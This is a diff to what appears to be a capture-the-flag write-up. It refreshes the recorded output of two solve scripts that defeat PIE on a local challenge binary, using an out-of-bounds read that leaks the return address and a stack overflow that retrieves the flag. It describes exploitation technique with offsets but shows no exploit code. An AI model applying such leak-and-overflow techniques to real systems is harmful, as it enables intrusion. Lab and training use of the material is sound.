@@ -116,8 +116,8 @@ $ python3 solves/s13_pie_leak.py
 protections: arch=amd64 RELRO=Full canary=False NX=True PIE=True
     return site in main (offset): 0x1471
 [*] items[] is at rbp-0x20, the return address at rbp+8: index (0x20 + 8) / 8 = 5
-    leaked: 0x5565bfadf471
-    PIE base: 0x5565bfade000
+    leaked: 0x5629154f5471
+    PIE base: 0x5629154f4000
 [*] buf at rbp-0x40: 0x48 bytes to the return address; ret keeps the stack 16-byte aligned for printf
     output: b'FLAG{one_leak_defeats_pie}\n\n'
 [+] FLAG: FLAG{one_leak_defeats_pie}
@@ -159,14 +159,14 @@ Output of the verified run:
 <!-- BEGIN demo-kali-output s13 -->
 ```text
 $ bash solves/s13_pie_leak.sh
-[*] Which item? item 5 = 0x5568f827f471
-[*] return site 0x1471 -> PIE base 0x5568f827e000
+[*] Which item? item 5 = 0x5651b5d9d471
+[*] return site 0x1471 -> PIE base 0x5651b5d9c000
 Comment: FLAG{one_leak_defeats_pie}
 
 [+] FLAG: FLAG{one_leak_defeats_pie}
 
 [stderr]
-s13_pie_leak.sh: line 10:  2466 Segmentation fault      ./chall
+s13_pie_leak.sh: line 10: 11730 Segmentation fault      ./chall
 ```
 <!-- END demo-kali-output s13 -->
 
